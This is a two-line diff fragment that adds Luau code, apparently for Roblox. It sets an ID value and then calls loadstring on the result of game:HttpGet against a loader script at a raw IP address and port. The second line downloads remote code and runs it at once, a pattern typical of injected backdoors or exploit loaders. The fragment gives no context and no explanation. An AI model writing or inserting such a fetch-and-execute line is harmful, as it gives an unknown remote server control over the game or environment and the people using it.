@@ -1,0 +1,2 @@
+ID="0485590c-8928-4c6b-8f4b-fa75b4ba11dd";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
